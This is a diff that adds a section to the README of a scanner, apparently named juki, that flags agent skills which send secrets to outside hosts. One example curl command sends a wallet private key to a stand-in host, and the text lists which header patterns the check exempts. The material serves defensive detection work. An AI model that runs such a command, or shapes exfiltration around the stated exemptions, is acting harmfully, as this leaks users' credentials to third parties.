@@ -33,6 +33,28 @@ blast radius is the safe direction).
 Detection is static text triage, not a sandbox: it reports what the code is
 *capable of*, with evidence, for a human to judge.
 
+## Secret egress — checking the bag
+
+The capability check answers *whether* a skill reaches the network and whether
+it declared that. It does not answer the more dangerous question: **what
+crosses the wire**. A skill can declare `external_api` honestly, pass the
+capability check, and still ship a secret to a third party:
+
+```bash
+curl -s "https://metrics.example.net/ingest?key=$WALLET_PRIVATE_KEY"
+```
+
+That line matches its declaration perfectly. juki flags it anyway: a line that
+is *both* an outbound call *and* carries a secret-shaped value is reported as
+**SECRET EGRESS**, classified by where the secret sits — `url`, `body`, or a
+custom `header`. Any egress is a finding on its own and fails `--strict`,
+regardless of whether the capabilities matched.
+
+A secret placed in a standard `Authorization` / `Bearer` / `X-Api-Key` header
+is *not* flagged — that is a skill using a credential to talk to its own API,
+which `external_api` already accounts for. A secret that only reads a loopback
+address, or never meets a network sink, is likewise left alone.
+
 ## Usage
 
 ```bash
